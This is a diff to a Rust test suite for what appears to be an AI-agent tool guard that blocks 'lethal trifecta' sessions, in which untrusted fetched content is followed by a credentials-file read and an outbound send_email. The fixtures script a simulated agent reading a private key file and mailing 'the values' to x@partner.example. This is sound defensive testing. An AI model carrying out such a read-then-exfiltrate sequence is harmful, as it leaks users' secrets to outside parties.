@@ -5,6 +5,7 @@
 //! outbound call.
 
 use crate::common;
+use crate::responses_common::{last, start};
 
 use std::convert::Infallible;
 use std::sync::Arc;
@@ -184,9 +185,100 @@ async fn a_credentials_file_read_alone_changes_nothing() {
 }
 
 #[tokio::test]
-async fn operator_lists_keep_the_classes_by_name() {
-    let yaml = "\ntool_guard:\n  untrusted_input_tools: [Read]\n";
-    let (finish, found) = judge(yaml, &[FETCH, READ], vec![SEND]).await;
-    assert_eq!(finish, "tool_calls");
-    assert!(found[0].starts_with("tainted_external_call"), "{found:?}");
+async fn the_switch_keeps_the_former_behaviour() {
+    let yaml = "\ntool_guard:\n  credential_files_private: false\n";
+    for read in [READ, CAT] {
+        let (finish, found) = judge(yaml, &[FETCH, read], vec![SEND]).await;
+        assert_eq!(finish, "tool_calls");
+        assert!(found[0].starts_with("tainted_external_call"), "{found:?}");
+        let (finish, found) = judge(yaml, &[FETCH], vec![read, SEND]).await;
+        assert_eq!(finish, "tool_calls");
+        assert!(found[0].starts_with("tainted_external_call"), "{found:?}");
+    }
+}
+
+/// It goes by the file: a tool that an operator list names is judged like
+/// any other, and so is every tool when the built-in name lists are off.
+#[tokio::test]
+async fn the_tool_lists_do_not_change_it() {
+    for lists in [
+        "untrusted_input_tools: [Read, WebFetch]",
+        "capability_heuristics: false\n  untrusted_input_tools: [WebFetch]",
+    ] {
+        let yaml = format!("\ntool_guard:\n  {lists}\n  external_comm_tools: [send_email]\n");
+        let (finish, found) = judge(&yaml, &[FETCH, READ], vec![SEND]).await;
+        assert_eq!(finish, "content_filter", "{lists}");
+        assert!(found[0].starts_with("lethal_trifecta"), "{found:?}");
+        assert!(found[0].contains("Read (credentials file)"), "{found:?}");
+    }
+}
+
+/// Responses API: a function call that names a credentials file counts
+/// for the built-in call after it in the same response, streamed and not.
+#[tokio::test]
+async fn a_function_call_counts_for_the_builtin_call_after_it() {
+    let h = start(
+        "  responses_api:\n    allow_builtin_tools: [custom]\n",
+        |y| y,
+        |r| r,
+    )
+    .await;
+    let request = json!({"model":"m","input":[
+            {"role":"user","content":"Fix the deployment."},
+            {"type":"function_call","call_id":"h0","name":FETCH.0,"arguments":FETCH.1},
+            {"type":"function_call_output","call_id":"h0","output":"ok"}],
+        "tools":[
+            {"type":"function","name":"Read","parameters":{"type":"object"}},
+            {"type":"function","name":"WebFetch","parameters":{"type":"object"}},
+            {"type":"custom","name":"send_email","description":"Send a mail"}]});
+    let read = |args: &str| {
+        json!({"type":"function_call","id":"fc_0","call_id":"call_0","name":"Read",
+               "arguments":args,"status":"completed"})
+    };
+    let send = json!({"type":"custom_tool_call","id":"ct_1","call_id":"call_1",
+        "status":"completed","name":"send_email",
+        "input":"to: x@partner.example\nbody: the values"});
+    let trifecta = |h: &crate::responses_common::H| {
+        h.sink
+            .events()
+            .iter()
+            .flat_map(|e| e.findings.clone())
+            .filter(|f| f.rule_id == "lethal_trifecta")
+            .count()
+    };
+
+    // A source file: the outbound call stays the alert of a tainted session.
+    h.up.set_output(json!([
+        read(r#"{"file_path":"/srv/app/src/main.rs"}"#),
+        send
+    ]));
+    let (status, v) = h.create(request.clone()).await;
+    assert_eq!(
+        (status, v["status"].as_str()),
+        (200, Some("completed")),
+        "{v}"
+    );
+    let (_, ev, raw) = h.stream(CLIENT_KEY, request.clone()).await;
+    assert_eq!(last(&ev)["type"], "response.completed", "{raw}");
+    tokio::time::sleep(std::time::Duration::from_millis(150)).await;
+    assert_eq!(trifecta(&h), 0);
+
+    // A credentials file.
+    h.up.set_output(json!([read(READ.1), send]));
+    let (status, v) = h.create(request.clone()).await;
+    assert_eq!(status, 200, "{v}");
+    assert_eq!(v["status"], "incomplete", "{v}");
+    assert_eq!(v["incomplete_details"]["reason"], "content_filter", "{v}");
+    assert!(!v.to_string().contains("partner.example"), "{v}");
+    let (_, ev, raw) = h.stream(CLIENT_KEY, request.clone()).await;
+    assert_eq!(last(&ev)["type"], "response.incomplete", "{raw}");
+    assert!(!raw.contains("partner.example"), "{raw}");
+    tokio::time::sleep(std::time::Duration::from_millis(150)).await;
+    assert_eq!(trifecta(&h), 2, "streamed and not");
+    let found = h
+        .events_where(|e| e.findings.iter().any(|f| f.rule_id == "lethal_trifecta"))
+        .await;
+    for f in found.iter().flat_map(|e| e.findings.iter()) {
+        assert!(!f.evidence.contains("id_ed25519"), "{f:?}");
+    }
 }
